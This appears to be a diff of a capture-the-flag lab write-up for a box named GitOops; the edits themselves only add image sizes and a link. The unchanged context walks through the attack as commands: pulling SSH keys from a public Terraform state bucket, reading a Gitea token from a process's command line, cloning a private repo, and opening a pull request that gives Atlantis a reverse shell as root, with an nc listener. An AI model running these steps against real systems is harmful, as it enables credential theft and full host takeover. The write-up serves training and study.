@@ -70,7 +70,7 @@ rustscan -a $target -- -A -sC -sV</code></pre></div>
 Port 80 redirects to HTTPS, whose title is <strong>Gitea</strong>. The second SSH is a <em>Go</em> server, not OpenSSH: Gitea ships its own, so 2222 is Git-over-SSH. <code>root</code> over both SSH ports gives <code>Permission denied (publickey)</code>, so I needed a key. The site only answers on a vhost, so add it (and the Atlantis one, needed later) to <code>/etc/hosts</code>:
 <div class="term"><div class="bar"><span>recon</span><button class="cp">copy</button></div><pre><code>echo "$target gitoops.local atlantis.gitoops.local" | sudo tee -a /etc/hosts</code></pre></div>
 dirsearch on the root found nothing, so I browsed it.</div><div class="why"><b>Result</b>A <strong>Gitea</strong> instance with one public repository. Port 2222 is Gitea's own SSH server.</div>
-<figure><img alt="Gitea homepage" loading="lazy" src="img/01-gitea-homepage.png"/><figcaption>Fig. 1 · Gitea at gitoops.local</figcaption></figure>
+<figure><img width="1913" height="1052" alt="Gitea homepage" loading="lazy" src="img/01-gitea-homepage.png"/><figcaption>Fig. 1 · Gitea at gitoops.local</figcaption></figure>
 </div></div><div class="hop" id="h2" data-hop="2"><div class="side"><div class="n">02</div><div class="via">Foothold</div></div><div><h3>Foothold: state file in a public bucket</h3>
 <h4>Hypothesis</h4><div>Five Terraform files in a public repo: look for hard-coded values or a remote backend.</div><h4>Action</h4><div><code>settings.tf</code> names an S3 backend bucket, and its latest commit (“Update backend to use S3”) is authored by <strong><code>alexis</code></strong>: a username to remember. Terraform keeps full resource state there, including provider-generated secrets.
       <div class="term"><div class="bar"><span>foothold</span><button class="cp">copy</button></div><pre><code>aws s3 ls s3://gitoops-4ulyqvxd8nn6hlsc/ --no-sign-request --recursive
@@ -80,9 +80,9 @@ aws s3 cp s3://gitoops-4ulyqvxd8nn6hlsc/gitcorp/terraform.tfstate . --no-sign-re
 chmod 600 ida_rsa
 ssh -i ida_rsa alexis@gitoops.local</code></pre></div>
 Pasting the JSON string by hand leaves literal <code>\n</code> and ssh says <code>invalid format</code>; <code>chmod 600</code> is required too. The key belongs to the EC2 instance (<code>key_name: gitoops</code>) and <code>root</code> was refused, so the login is a normal user: <code>alexis</code>, the commit author from the public repo. <code>flag.txt</code> in its home is the user flag.</div>
-<figure><img alt="settings.tf showing the S3 backend" loading="lazy" src="img/04-settings-tf-s3-bucket.png"/><figcaption>Fig. 2 · settings.tf: the backend bucket</figcaption></figure>
-<figure><img alt="SSH session as alexis" loading="lazy" src="img/05-ssh-as-alexis.png"/><figcaption>Fig. 3 · SSH as alexis</figcaption></figure>
-<figure><img alt="User flag, redacted" loading="lazy" src="img/06-user-flag-redacted.png"/><figcaption>Fig. 3b · User flag (redacted)</figcaption></figure>
+<figure><img width="932" height="605" alt="settings.tf showing the S3 backend" loading="lazy" src="img/04-settings-tf-s3-bucket.png"/><figcaption>Fig. 2 · settings.tf: the backend bucket</figcaption></figure>
+<figure><img width="642" height="637" alt="SSH session as alexis" loading="lazy" src="img/05-ssh-as-alexis.png"/><figcaption>Fig. 3 · SSH as alexis</figcaption></figure>
+<figure><img width="628" height="123" alt="User flag, redacted" loading="lazy" src="img/06-user-flag-redacted.png"/><figcaption>Fig. 3b · User flag (redacted)</figcaption></figure>
 </div></div><div class="hop" id="h3" data-hop="3"><div class="side"><div class="n">03</div><div class="via">Enumeration as alexis</div></div><div><h3>Enumeration as alexis</h3>
 <h4>Action</h4><div><code>/opt/atlantis</code> exists and <code>ps aux</code> shows Atlantis running <strong>as root</strong>. Atlantis runs <code>terraform plan</code>/<code>apply</code> from PR comments; its own docs warn that anyone who can open a PR against a watched repo can execute code on the host. <code>repo.yaml</code> had no restrictions on the workflow. The process arguments are world-readable:
       <div class="term"><div class="bar"><span>enumeration as alexis</span><button class="cp">copy</button></div><pre><code>tr '\0' ' ' &lt; /proc/942/cmdline
@@ -90,12 +90,12 @@ Pasting the JSON string by hand leaves literal <code>\n</code> and ssh says <cod
 --gitea-token=&lt;GITEA_TOKEN&gt;
 --gitea-webhook-secret=&lt;WEBHOOK_SECRET&gt;
 --repo-allowlist=gitoops.local/gitCorp/private</code></pre></div></div><div class="why"><b>Result</b>A Gitea API token, a webhook secret, and the name of a repo I couldn't see: <code>gitCorp/private</code> (404 for alexis).</div>
-<figure><img alt="Atlantis security docs" loading="lazy" src="img/07-atlantis-docs-exploits.png"/><figcaption>Fig. 4 · Atlantis docs: PR-driven code execution is a documented risk</figcaption></figure>
-<figure><img alt="Private repo 404 for alexis" loading="lazy" src="img/09-private-repo-404.png"/><figcaption>Fig. 5 · gitCorp/private is invisible to alexis</figcaption></figure>
+<figure><img width="774" height="670" alt="Atlantis security docs" loading="lazy" src="img/07-atlantis-docs-exploits.png"/><figcaption>Fig. 4 · Atlantis docs: PR-driven code execution is a documented risk</figcaption></figure>
+<figure><img width="948" height="596" alt="Private repo 404 for alexis" loading="lazy" src="img/09-private-repo-404.png"/><figcaption>Fig. 5 · gitCorp/private is invisible to alexis</figcaption></figure>
 </div></div><div class="hop" id="h4" data-hop="4"><div class="side"><div class="n">04</div><div class="via">Reaching the private repo</div></div><div><h3>Reaching the private repo</h3>
 <h4>Action</h4><div><code>GET /api/v1/user</code> with the token returns user id 3, login <code>atlantis</code>, <code>is_admin: false</code>: a valid non-admin bot. <code>GET /api/v1/user/repos</code> lists <code>gitCorp/public</code> and <code>gitCorp/private</code> (SSH URL <code>ssh://gitea@gitoops.local:2222/gitCorp/private.git</code>). Cloning with the token as the password works:
       <div class="term"><div class="bar"><span>reaching the private repo</span><button class="cp">copy</button></div><pre><code>git clone https://atlantis:&lt;GITEA_TOKEN&gt;@gitoops.local/gitCorp/private.git</code></pre></div></div><div class="why"><b>Result</b><code>ls</code> shows just a <code>README.md</code>, but this is the repo Atlantis is allowed to run.</div>
-<figure><img alt="Cloning the private repo" loading="lazy" src="img/10-gitea-forum-clone-with-token.png"/><figcaption>Fig. 6 · Clone with the bot token</figcaption></figure>
+<figure><img width="721" height="686" alt="Cloning the private repo" loading="lazy" src="img/10-gitea-forum-clone-with-token.png"/><figcaption>Fig. 6 · Clone with the bot token</figcaption></figure>
 <div class="why"><b>Dead ends</b>Flipping the repo to public failed (<code>user should be an owner or a collaborator with admin write</code>). Pushing a branch with the token was rejected (<code>User permission denied for writing</code>). My attempt to grant the bot write access went to <code>gitea.com</code> instead of the local server, a typo. The write path turned out to be the SSH key from the state file, which Gitea accepts on port 2222:
     <div class="term"><div class="bar"><span>reaching the private repo</span><button class="cp">copy</button></div><pre><code>GIT_SSH_COMMAND="ssh -i ida_rsa -o IdentitiesOnly=yes" \
   git clone ssh://gitea@gitoops.local:2222/gitCorp/private.git</code></pre></div></div>
@@ -109,8 +109,8 @@ Pasting the JSON string by hand leaves literal <code>\n</code> and ssh says <cod
 <div class="term"><div class="bar"><span>exploitation</span><button class="cp">copy</button></div><pre><code>curl -k -X POST https://gitoops.local/api/v1/repos/gitCorp/private/pulls \
   -H "Authorization: Token &lt;GITEA_TOKEN&gt;" -H 'Content-Type: application/json' \
   -d '{ "base": "main", "head": "rs", "title": "tf reverse shell" }'</code></pre></div></div><div class="why"><b>Result</b>Atlantis ran the provisioner as <code>root</code>; the shell connected back. Root flag captured.</div>
-<figure><img alt="Atlantis UI plan job" loading="lazy" src="img/11-atlantis-ui-plan-job.png"/><figcaption>Fig. 7 · The PR shows up as a plan job in Atlantis</figcaption></figure>
-<figure><img alt="Root shell, flag redacted" loading="lazy" src="img/12-root-flag-redacted.png"/><figcaption>Fig. 8 · Root on the host (flag redacted)</figcaption></figure>
+<figure><img width="1624" height="819" alt="Atlantis UI plan job" loading="lazy" src="img/11-atlantis-ui-plan-job.png"/><figcaption>Fig. 7 · The PR shows up as a plan job in Atlantis</figcaption></figure>
+<figure><img width="1152" height="198" alt="Root shell, flag redacted" loading="lazy" src="img/12-root-flag-redacted.png"/><figcaption>Fig. 8 · Root on the host (flag redacted)</figcaption></figure>
 </div></div></section>
 <section id="attack"><span class="eyebrow">Mapping</span><h2>MITRE ATT&amp;CK mapping</h2>
 
@@ -175,6 +175,7 @@ nc -lvnp 4444</code></pre></div>
 <section id="more"><span class="eyebrow">Keep reading</span><h2>More case files</h2>
 
 <ul>
+<li><a href="/writeups/edge/">HackSmarter: Edge</a></li>
 <li><a href="/writeups/martiniad/">HackSmarter: MartiniAD</a></li>
 <li><a href="/writeups/kitsune/">HackSmarter: Kitsune</a> · <a href="https://medium.com/@antisocialstare/hacksmarter-kitsune-from-a-guest-share-to-domain-admin-8628fe019b98" rel="noopener noreferrer" target="_blank">Medium ↗</a></li>
 <li><a href="/writeups/attacktive-directory/">TryHackMe: Attacktive Directory</a> · <a href="https://medium.com/@antisocialstare/tryhackme-attacktive-directory-writeup-a061dd62cedf" rel="noopener noreferrer" target="_blank">Medium ↗</a></li>
